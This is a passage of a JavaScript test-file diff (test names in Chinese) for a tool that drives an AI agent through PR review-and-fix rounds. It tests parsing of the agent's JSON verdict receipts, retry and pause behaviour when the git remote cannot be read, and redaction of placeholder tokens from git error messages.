+  const text = '改了。\n```json\n{"verdicts":[{"path":"a.ts","verdict":"fixed","why":"示例 ```ts\\nconst x=1\\n``` 已同步"}],"note":"ok"}\n```';
+  const out = parseVerdict(text);
+  assert.equal(out.ok, true);
+  assert.equal(out.verdicts[0].why, "示例 ```ts\nconst x=1\n``` 已同步");
+});
+
+check("回执：末尾围栏整体解析失败时，仍允许从里面捞回一份", () => {
+  const text = '改了。\n```json\n{"foo":1}\n{"verdicts":[{"path":"b.ts","verdict":"fixed"}],"note":"救回来"}\n```';
+  const out = parseVerdict(text);
+  assert.equal(out.ok, true);
+  assert.equal(out.note, "救回来");
+});
+
+check("回执：正文里先贴一段代码块，回执以裸 JSON 结尾也能解析", () => {
+  // 收尾的 ``` 也满足「围栏开口」样式；如果把它当开口，span 会盖到全文，
+  // 把后面的裸回执整份拉黑（第 19 轮实测）。
+  const text = '改了。\n先看这段：\n```ts\nconst x = 1;\n```\n{"verdicts":[{"path":"c.ts","verdict":"fixed","why":"补了"}],"note":"ok"}';
+  const out = parseVerdict(text);
+  assert.equal(out.ok, true);
+  assert.equal(out.verdicts[0].path, "c.ts");
+});
+
+check("回执：条目超过 40 条也能从裸 JSON 里解析（不再有窗口上限）", () => {
+  const rows = Array.from({ length: 45 }, (_, i) => ({ path: `f${i}.ts`, line: i + 1, verdict: "fixed" }));
+  const out = parseVerdict(`改了。${JSON.stringify({ verdicts: rows, note: "ok" })}`);
+  assert.equal(out.ok, true);
+  assert.equal(out.verdicts.length, 45);
+});
+
+check("回执：裸的顶层数组（条目 >= 40）也能解析", () => {
+  const rows = Array.from({ length: 41 }, (_, i) => ({ path: `g${i}.ts`, verdict: "fixed" }));
+  const out = parseVerdict(`改了。${JSON.stringify(rows)}`);
+  assert.equal(out.ok, true);
+  assert.equal(out.verdicts.length, 41);
+});
+
+check("回执：前面带冒号 / 键序不是 first 的裸回执也能解析", () => {
+  const a = parseVerdict('Receipt: {"verdicts":[{"path":"a.ts","verdict":"fixed"}]}');
+  assert.equal(a.ok, true);
+  const b = parseVerdict('done. {"note":"ok","verdicts":[{"path":"b.ts","verdict":"fixed"}]}');
+  assert.equal(b.ok, true);
+  const c = parseVerdict('done. [{"verdict":"fixed","path":"c.ts"}]');
+  assert.equal(c.ok, true);
+  assert.equal(c.verdicts[0].path, "c.ts");
+});
+
+check("回执：正文先贴形似回执的示例、真正的回执在后，取最后一份", () => {
+  const example = JSON.stringify({ verdicts: [{ path: "example.ts", verdict: "fixed", why: "示例" }], note: "示例" });
+  const real = JSON.stringify({ verdicts: [{ path: "real.ts", verdict: "fixed", why: "真的" }], note: "真的收尾" });
+  const out = parseVerdict(`照着这个格式：${example}\n本轮：${real}`);
+  assert.equal(out.ok, true);
+  assert.equal(out.verdicts[0].path, "real.ts");
+  assert.equal(out.note, "真的收尾");
+});
+
+check("回执：结尾是多空白时，已闭合的裸回执照收", () => {
+  const real = JSON.stringify({ verdicts: [{ path: "a.ts", verdict: "fixed" }], note: "ok" });
+  const out = parseVerdict(`小结。${real}\n\n`);
+  assert.equal(out.ok, true);
+  assert.equal(out.note, "ok");
+});
+
+check("回执：漏写收尾围栏也认（与页面 dangling 分支同一口径）", () => {
+  const out = parseVerdict('改了。\n```json\n{"verdicts":[{"path":"a.ts","verdict":"fixed"}]}');
+  assert.equal(out.ok, true);
+  assert.equal(out.verdicts[0].path, "a.ts");
+});
+
+await checkAsync("读不到远端 ≠ 没推：重试仍失败就暂停 push-unreadable，带上 git 的原话，不断言「没推」", async () => {
+  const gitErr = "fatal: unable to access 'https://github.com/x/y.git/': Failed to connect to github.com port 443";
+  const host = makeHost({ async remoteHead() { return { sha: "", error: gitErr }; } });
+  const runner = mkRunner(host, [0, 0]); // 重试间隔 0：一共试 3 次
+  runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
+  await reviewRound(runner, host, ["k1"]);
+  host.state.running = false;
+  host.state.head = "s1";
+  host.state.last = '{"verdicts":[{"path":"f0.ts","line":1,"verdict":"fixed"}]}';
+  runner.tick();
+  await settle(60); // 重试之间真的等定时器
+  const st = runner.get(S);
+  assert.equal(st.status, "paused");
+  assert.equal(st.reasonCode, "push-unreadable", "不能挂成 push-failed（那是在断言一件不知道的事）");
+  assert.match(st.reason, /读不到远端 feat\/x/);
+  assert.match(st.reason, /Failed to connect/, "git 的原话必须带出来，不然用户没法判断是网络还是权限");
+  assert.match(st.reason, /核对不了/);
+  assert.doesNotMatch(st.reason, /没推上去/, "读不到的时候不许断言提交没推");
+  assert.equal(st.rounds[0].fix.pushed, false);
+  assert.match(st.rounds[0].fix.remoteError, /Failed to connect/, "失败原因跟着落盘，给页面用");
+  assert.match(host.logs.join("\n"), /try 3\/3/, "每次重试都进桥日志");
+});
+
+await checkAsync("读远端抖一下：重试读到本轮提交就算推了，不整轮误报", async () => {
+  let n = 0;
+  const host = makeHost({
+    async remoteHead() {
+      n += 1;
+      // 前两次像网络抖动，第三次读到了 —— 就是 #783 那次 22:03 的处境（远端早就有了）
+      return n < 3 ? { sha: "", error: "fatal: the remote end hung up unexpectedly" } : { sha: this.state.head, error: "" };
+    },
+  });
+  const runner = mkRunner(host, [0, 0]);
+  runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
+  await reviewRound(runner, host, ["k1"]);
+  host.state.running = false;
+  host.state.head = "s1";
+  host.state.last = '{"verdicts":[{"path":"f0.ts","line":1,"verdict":"fixed"}]}';
+  runner.tick();
+  await settle(60); // 重试之间真的等定时器
+  const st = runner.get(S);
+  assert.equal(st.rounds[0].fix.pushed, true);
+  assert.equal(st.rounds[0].fix.remoteError, "");
+  assert.equal(st.status, "running");
+  assert.equal(st.reasonCode, "");
+  assert.equal(st.rounds.length, 2, "核对过了就该开下一轮评审");
+});
+
+await checkAsync("远端真没这条分支（读到了、就是空）→ 仍是 push-failed，但不冒充网络错误", async () => {
+  const host = makeHost({ async remoteHead() { return { sha: "", error: "" }; } });
+  const runner = mkRunner(host);
+  runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
+  await reviewRound(runner, host, ["k1"]);
+  host.state.running = false;
+  host.state.head = "s1";
+  host.state.last = '{"verdicts":[{"path":"f0.ts","line":1,"verdict":"fixed"}]}';
+  runner.tick();
+  await flush();
+  const st = runner.get(S);
+  assert.equal(st.status, "paused");
+  assert.equal(st.reasonCode, "push-failed");
+  assert.match(st.reason, /没有这条分支/);
+});
+
+await checkAsync("push-unreadable 后点「继续」：只重核一次，不重发修复指令（agent 会回「已修」）", async () => {
+  let broken = true;
+  const host = makeHost({
+    async remoteHead() {
+      return broken ? { sha: "", error: "fatal: unable to access: Failed to connect" } : { sha: this.state.head, error: "" };
+    },
+  });
+  const runner = mkRunner(host, [0]);
+  runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
+  await reviewRound(runner, host, ["k1"]);
+  host.state.running = false;
+  host.state.head = "s1";
+  host.state.last = '{"verdicts":[{"path":"f0.ts","line":1,"verdict":"fixed"}]}';
+  runner.tick();
+  await settle(60); // 重试之间真的等定时器
+  const st0 = runner.get(S);
+  assert.equal(st0.reasonCode, "push-unreadable");
+  const promptsBefore = host.prompts.length;
+  const roundsBefore = st0.rounds.length;
+  broken = false; // 网络回来了
+  const out = runner.continue(S);
+  assert.equal(out.ok, true);
+  await settle(60);
+  const st = runner.get(S);
+  assert.equal(host.prompts.length, promptsBefore, "不该再发一条修复指令");
+  assert.equal(st.rounds[0].fix.pushed, true, "重核一下就够了");
+  assert.equal(st.status, "running");
+  assert.equal(st.rounds.length, roundsBefore + 1, "直接往下走，开下一轮评审");
+});
+
+await checkAsync("收尾持 busy：push-unreadable 后「继续」与 tick 撞上，只收尾一次、只开一轮新评审", async () => {
+  let mode = "broken";
+  let release = null;
+  const host = makeHost({
+    async remoteHead() {
+      if (mode === "broken") return { sha: "", error: "fatal: unable to access: Failed to connect" };
+      // 「继续」那一次：卡在这里，模拟核对真的在跑（网络慢）
+      return new Promise((resolve) => {
+        release = () => resolve({ sha: this.state.head, error: "" });
+      });
+    },
+  });
+  const runner = mkRunner(host, [0]);
+  runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
+  await reviewRound(runner, host, ["k1"]);
+  host.state.running = false;
+  host.state.head = "s1";
+  host.state.last = '{"verdicts":[{"path":"f0.ts","line":1,"verdict":"fixed"}]}';
+  runner.tick();
+  await settle(60);
+  assert.equal(runner.get(S).reasonCode, "push-unreadable");
+  const roundsBefore = runner.get(S).rounds.length;
+  mode = "slow";
+  runner.continue(S);
+  await flush();
+  assert.ok(release, "「继续」该已经在核远端上");
+  // 核对没回来之前，tick 再进两次也不许各跑一遍收尾（否则会各开一轮评审）
+  runner.tick();
+  runner.tick();
+  await flush();
+  release();
+  await settle(30);
+  const st = runner.get(S);
+  assert.equal(st.rounds.length, roundsBefore + 1, "只许开一轮新评审");
+  assert.equal(st.rounds[0].fix.pushed, true);
+  assert.equal(st.status, "running");
+});
+
+await checkAsync("重试窗口不上头：按了停止就不再等网络，当场收回去", async () => {
+  const host = makeHost({
+    async remoteHead() {
+      return { sha: "", error: "fatal: unable to access 'https://github.com/x/y.git/': Failed to connect" };
+    },
+  });
+  const runner = mkRunner(host, [40, 40]); // 间隔放宽一点，好在两次之间按停
+  runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
+  await reviewRound(runner, host, ["k1"]);
+  host.state.running = false;
+  host.state.head = "s1";
+  host.state.last = '{"verdicts":[{"path":"f0.ts","line":1,"verdict":"fixed"}]}';
+  runner.tick();
+  await settle(10); // 第一次 ls-remote 失败，正卡在间隔里
+  runner.stop(S);
+  await settle(120); // 要快得多于「把三次重试走完」（80ms+）就说明没白等
+  const st = runner.get(S);
+  assert.equal(st.status, "stopped", "按停之后不该把重试窗口走完才收口");
+});
+
+await checkAsync("重试有总时长预算：预算用光就不再试，拿着最后一次结果收口", async () => {
+  const host = makeHost({ async remoteHead() { return { sha: "", error: "fatal: connection timed out" }; } });
+  const runner = mkRunner(host, [0, 0]);
+  runner.pushRetryBudgetMs = 0; // 预算为零：第一次失败后就不该再试
+  runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
+  await reviewRound(runner, host, ["k1"]);
+  host.state.running = false;
+  host.state.head = "s1";
+  host.state.last = '{"verdicts":[{"path":"f0.ts","line":1,"verdict":"fixed"}]}';
+  runner.tick();
+  await settle(40);
+  const st = runner.get(S);
+  assert.equal(st.reasonCode, "push-unreadable");
+  assert.match(host.logs.join("\n"), /try 1\/3/);
+  assert.doesNotMatch(host.logs.join("\n"), /try 2\/3/, "预算用光后不该再试第二次");
+});
+
+check("git 错误里不带凭据：URL 的 userinfo 与 token 参数都要抹掉", () => {
+  assert.equal(
+    redactGitError("fatal: unable to access 'https://x-access-token:ghp_secret123@github.com/o/r.git/': Failed to connect\nwarning: 第二行"),
+    "fatal: unable to access 'https://<REDACTED>@github.com/o/r.git/': Failed to connect",
+    "只留第一行、且令牌必须被抹掉",
+  );
+  assert.equal(
+    redactGitError("fatal: unable to access 'https://h/r.git?access_token=abc&x=1'"),
+    "fatal: unable to access 'https://h/r.git?access_token=<REDACTED>&x=1'",
+  );
+  // 不带凭据的句子原样保留（别把普通信息也抹了）
+  assert.equal(redactGitError("fatal: could not read Username\nother"), "fatal: could not read Username");
+  assert.equal(redactGitError(""), "");
+});
+
+await checkAsync("读远端抛异常也不带凭据：异常里的 URL 凭证要抹掉才进日志与面板", async () => {
+  const host = makeHost({
+    async remoteHead() {
+      throw new Error("fatal: unable to access 'https://x-access-token:ghp_secret@github.com/o/r.git/': Failed to connect");
+    },
+  });
+  const runner = mkRunner(host);
+  runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
+  await reviewRound(runner, host, ["k1"]);
+  host.state.running = false;
+  host.state.head = "s1";
+  host.state.last = '{"verdicts":[{"path":"f0.ts","line":1,"verdict":"fixed"}]}';
+  runner.tick();
+  await settle(30);
+  const st = runner.get(S);
+  assert.equal(st.reasonCode, "push-unreadable");
+  const everything = [st.reason, st.rounds[0].fix.remoteError, host.logs.join("\n")].join("\n");
+  assert.doesNotMatch(everything, /ghp_secret/, "令牌不许落进状态文件 / 日志 / 面板");
+  assert.match(everything, /<REDACTED>/, "抹掉的位置要留痕");
 });
 
 if (failures) {
